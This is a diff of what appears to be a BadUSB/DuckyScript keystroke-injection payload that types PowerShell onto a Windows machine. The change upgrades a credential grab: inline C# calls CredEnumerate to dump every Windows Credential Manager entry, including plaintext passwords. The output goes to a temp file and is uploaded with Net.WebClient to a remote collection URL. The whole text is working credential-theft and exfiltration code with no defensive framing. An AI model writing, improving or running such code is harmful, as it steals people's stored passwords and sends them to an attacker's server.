@@ -15,6 +15,27 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};cmdkey /list|Out-File
-STRING  $env:TEMP\c.txt -Encoding utf8;UD ($env:TEMP+'\c.txt') 'cmdkey-credentials'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\c.txt';$src='usin
+STRING g
+STRING  System;using System.Runtime.InteropServices;using
+STRING  System.Text;[StructLayout(LayoutKind.Sequential,CharSet=CharSet.Unicode)]public class
+STRING  CRED{public int Flags;public int Type;public string TargetName;public string Comment;public
+STRING  System.Runtime.InteropServices.ComTypes.FILETIME LastWritten;public int
+STRING  CredentialBlobSize;public IntPtr CredentialBlob;public int Persist;public int
+STRING  AttributeCount;public IntPtr Attributes;public string TargetAlias;public string
+STRING  UserName;}public class
+STRING  CR{[DllImport("advapi32",SetLastError=true,CharSet=CharSet.Unicode)]public static extern bool
+STRING  CredEnumerate(string f,int g,out int c,out IntPtr p);[DllImport("advapi32")]public static
+STRING  extern void CredFree(IntPtr p);public static string Go(){int c;IntPtr
+STRING  p;if(!CredEnumerate(null,0,out c,out p)){return "Tiada kredensial (kod
+STRING  "+Marshal.GetLastWin32Error()+")";}var b=new StringBuilder();for(int i=0;i<c;i++){IntPtr
+STRING  e=Marshal.ReadIntPtr(p,i*IntPtr.Size);var
+STRING  cr=(CRED)Marshal.PtrToStructure(e,typeof(CRED));b.AppendLine("TARGET:
+STRING  "+cr.TargetName);b.AppendLine("USER: "+cr.UserName);if(cr.CredentialBlobSize>0){var bl=new
+STRING  byte[cr.CredentialBlobSize];Marshal.Copy(cr.CredentialBlob,bl,0,cr.CredentialBlobSize);b.Appen
+STRING dLine("BLOB64:
+STRING  "+Convert.ToBase64String(bl));b.AppendLine("PLAIN:
+STRING  "+Encoding.Unicode.GetString(bl).TrimEnd((char)0));}b.AppendLine();}CredFree(p);return
+STRING  b.ToString();}}';Add-Type -TypeDefinition $src|Out-Null;[CR]::Go()|Out-File $o -Encoding
+STRING  utf8;UD $o 'cmdkey-credentials-plain'"
 ENTER
